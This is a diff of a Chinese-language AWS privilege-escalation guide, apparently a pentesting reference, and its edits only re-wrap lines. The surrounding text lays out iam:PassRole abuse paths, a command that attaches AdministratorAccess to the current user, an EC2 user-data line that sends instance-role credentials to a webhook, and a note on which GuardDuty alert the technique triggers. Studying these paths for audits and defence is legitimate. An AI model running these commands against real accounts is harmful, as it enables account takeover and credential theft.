@@ -10,23 +10,30 @@ metadata:
 
 > 放弃之前，先谷歌一下如何解决这个问题。
 
-AWS 环境中的提权（Privilege Escalation）是最关键的攻击阶段之一。与传统操作系统提权不同，AWS 提权的核心在于 IAM 权限组合的滥用——一个看似无害的 `iam:PassRole` 权限，配合计算服务的创建权限，就能让攻击者获得任意角色的完整权限。AWS 拥有数百项权限，其中许多权限组合可构成提权链路。
+AWS 环境中的提权（Privilege Escalation）是最关键的攻击阶段之一。与传统操作系统提权不同，AWS 提权的核心在于 IAM
+权限组合的滥用——一个看似无害的 `iam:PassRole` 权限，配合计算服务的创建权限，就能让攻击者获得任意角色的完整权限。AWS
+拥有数百项权限，其中许多权限组合可构成提权链路。
 
-**核心要点**：`iam:PassRole` 是 AWS 提权中最普遍的向量。当 IAM Policy 使用 `NotAction` 排除某些操作时，可能隐式授予了包括 PassRole 在内的大量敏感权限。
+**核心要点**：`iam:PassRole` 是 AWS 提权中最普遍的向量。当 IAM Policy 使用 `NotAction`
+排除某些操作时，可能隐式授予了包括 PassRole 在内的大量敏感权限。
 
 ## 深入参考
 
 识别到具体提权集群后，加载对应参考文档获取完整技术细节：
 
-- IAM/STS/Organizations 核心提权 → 读 [references/iam-sts-privesc.md](references/iam-sts-privesc.md)
-- 计算服务提权（EC2/Lambda/ECS/Glue 等） → 读 [references/compute-privesc.md](references/compute-privesc.md)
-- 其他服务提权（S3/DynamoDB/KMS 等） → 读 [references/service-privesc.md](references/service-privesc.md)
+- IAM/STS/Organizations 核心提权 → 读
+  [references/iam-sts-privesc.md](references/iam-sts-privesc.md)
+- 计算服务提权（EC2/Lambda/ECS/Glue 等） → 读
+  [references/compute-privesc.md](references/compute-privesc.md)
+- 其他服务提权（S3/DynamoDB/KMS 等） → 读
+  [references/service-privesc.md](references/service-privesc.md)
 
 ## 核心概念：PassRole
 
 ### 什么是 PassRole
 
-`iam:PassRole` 是一种特殊的 IAM 权限，允许用户将一个 IAM 角色"传递"给某个 AWS 服务。该服务随后以这个角色的身份运行，拥有角色的全部权限。
+`iam:PassRole` 是一种特殊的 IAM 权限，允许用户将一个 IAM 角色"传递"给某个 AWS
+服务。该服务随后以这个角色的身份运行，拥有角色的全部权限。
 
 **工作流程**：
 
@@ -70,7 +77,8 @@ aws iam get-policy-version --policy-arn <arn> --version-id <vid> \
 }
 ```
 
-**此策略隐式授予了 `iam:PassRole`、`iam:CreateUser`、`sts:AssumeRole` 等所有敏感权限**。这是实战中非常常见的配置错误。
+**此策略隐式授予了 `iam:PassRole`、`iam:CreateUser`、`sts:AssumeRole`
+等所有敏感权限**。这是实战中非常常见的配置错误。
 
 ## 提权决策树
 
@@ -164,7 +172,8 @@ aws iam attach-user-policy --user-name <current_user> \
   --policy-arn "arn:aws:iam::aws:policy/AdministratorAccess"
 ```
 
-**变体**：`iam:AttachGroupPolicy`（附加到所属组）、`iam:AttachRolePolicy`（附加到角色，需配合 AssumeRole）。
+**变体**：`iam:AttachGroupPolicy`（附加到所属组）、`iam:AttachRolePolicy`（附加到角色，需配合
+AssumeRole）。
 
 ### 路径 3：PassRole + Lambda — 最经典的 PassRole 提权
 
@@ -199,11 +208,13 @@ aws ec2 run-instances --image-id <ami_id> --instance-type t2.micro \
 curl http://169.254.169.254/latest/meta-data/iam/security-credentials/<role> | curl -X POST -d @- https://<webhook>'
 ```
 
-**注意**：从实例外部使用 EC2 角色凭据会触发 GuardDuty `UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration` 告警。
+**注意**：从实例外部使用 EC2 角色凭据会触发 GuardDuty
+`UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration` 告警。
 
 ### 路径 5：PassRole + ECS — 任务定义提权
 
-注册包含恶意容器的任务定义，从 ECS 元数据端点（`169.254.170.2`）获取任务角色凭据。Fargate 和 EC2 启动类型均可利用。也可使用 `--overrides` 直接覆盖已有任务的角色和命令。
+注册包含恶意容器的任务定义，从 ECS 元数据端点（`169.254.170.2`）获取任务角色凭据。Fargate 和 EC2 启动类型均可利用。也可使用
+`--overrides` 直接覆盖已有任务的角色和命令。
 
 ### 路径 6：PassRole + CloudFormation — 基础设施即代码提权
 
@@ -227,9 +238,11 @@ done
 
 ### 路径 9-10：Glue Job / Lambda 代码修改
 
-Glue Job 提权模式与 Lambda 类似但通过 S3 脚本执行。`lambda:UpdateFunctionCode` 无需 PassRole，直接修改已有函数代码——如果函数被自动触发（API Gateway、S3 事件等），注入代码将自动执行。
+Glue Job 提权模式与 Lambda 类似但通过 S3 脚本执行。`lambda:UpdateFunctionCode` 无需
+PassRole，直接修改已有函数代码——如果函数被自动触发（API Gateway、S3 事件等），注入代码将自动执行。
 
-**完整利用命令** → 读 [references/compute-privesc.md](references/compute-privesc.md) 和 [references/service-privesc.md](references/service-privesc.md)。
+**完整利用命令** → 读 [references/compute-privesc.md](references/compute-privesc.md) 和
+[references/service-privesc.md](references/service-privesc.md)。
 
 ## 按服务集群索引
 
@@ -258,7 +271,8 @@ Glue Job 提权模式与 Lambda 类似但通过 S3 脚本执行。`lambda:Update
 
 ### 计算服务集群
 
-所有基于 `iam:PassRole` + 计算服务创建权限的提权路径。攻击模式统一：创建计算资源 → 附加高权限角色 → 在计算资源内执行代码 → 窃取角色凭据。
+所有基于 `iam:PassRole` + 计算服务创建权限的提权路径。攻击模式统一：创建计算资源 → 附加高权限角色 → 在计算资源内执行代码 →
+窃取角色凭据。
 
 **主要技术分类**：
 
@@ -279,7 +293,8 @@ Glue Job 提权模式与 Lambda 类似但通过 S3 脚本执行。`lambda:Update
 | CodePipeline | CreatePipeline | PollForJobs (获取 S3 临时凭据) |
 | Elastic Beanstalk | CreateApplication + S3 写入 | RebuildEnvironment (代码替换) |
 
-涉及服务：EC2、Lambda、ECS/EKS、Glue、SageMaker、EMR、CodeBuild、CodePipeline、CodeStar、Elastic Beanstalk、AppRunner、Step Functions、DataPipeline、EventBridge Scheduler
+涉及服务：EC2、Lambda、ECS/EKS、Glue、SageMaker、EMR、CodeBuild、CodePipeline、CodeStar、Elastic
+Beanstalk、AppRunner、Step Functions、DataPipeline、EventBridge Scheduler
 
 → 读 [references/compute-privesc.md](references/compute-privesc.md)
 
@@ -303,7 +318,8 @@ Glue Job 提权模式与 Lambda 类似但通过 S3 脚本执行。`lambda:Update
 | Lightsail | `lightsail:DownloadDefaultKeyPair` | SSH 密钥获取（非 IAM 提权） |
 | Route53 | `route53:ChangeResourceRecordSets` | DNS 劫持辅助攻击 |
 
-涉及服务：S3、DynamoDB、RDS、KMS、SecretsManager、SNS、SQS、SSM、CloudFormation（无 PassRole）、Redshift、EBS、EFS、ECR、Lightsail 等
+涉及服务：S3、DynamoDB、RDS、KMS、SecretsManager、SNS、SQS、SSM、CloudFormation（无
+PassRole）、Redshift、EBS、EFS、ECR、Lightsail 等
 
 → 读 [references/service-privesc.md](references/service-privesc.md)
 
@@ -387,9 +403,11 @@ pmapper analysis --output results.txt
 
 ### AWS CDK 特殊提权路径
 
-使用 AWS CDK 的环境存在预置角色，遵循 `cdk-<qualifier>-<name>-<account>-<region>` 命名模式。默认 qualifier 为 `hnb659fds`。关键角色：
+使用 AWS CDK 的环境存在预置角色，遵循 `cdk-<qualifier>-<name>-<account>-<region>` 命名模式。默认
+qualifier 为 `hnb659fds`。关键角色：
 
-- `cdk-hnb659fds-cfn-exec-role-<account>-<region>` — CloudFormation 执行角色，通常有 `*/*` 权限
+- `cdk-hnb659fds-cfn-exec-role-<account>-<region>` — CloudFormation 执行角色，通常有
+  `*/*` 权限
 - `cdk-hnb659fds-deploy-role-<account>-<region>` — 部署角色
 
 如果可以 AssumeRole 到 deploy-role 或修改 CDK 项目源码，可注入恶意 CloudFormation 资源获取 Admin。
@@ -416,7 +434,8 @@ pmapper analysis --output results.txt
 ### 提权前置条件验证
 
 - **跨账户 AssumeRole**：需要目标角色信任策略允许攻击者账户，且攻击者账户自身策略允许 `sts:AssumeRole`
-- **PassRole 资源限制**：检查 `iam:PassRole` 的 `Resource` 字段——`*` 表示可传递任意角色，特定 ARN 表示只能传递指定角色
+- **PassRole 资源限制**：检查 `iam:PassRole` 的 `Resource` 字段——`*` 表示可传递任意角色，特定 ARN
+  表示只能传递指定角色
 - **服务信任关系**：传递的角色必须信任目标服务（如 Lambda 角色需信任 `lambda.amazonaws.com`）
 - **权限边界（Permissions Boundary）**：即使附加了 Admin 策略，权限边界可能限制实际生效的权限
 - **SCP（Service Control Policy）**：Organizations 的 SCP 可能限制成员账户的操作，即使拥有 Admin 权限
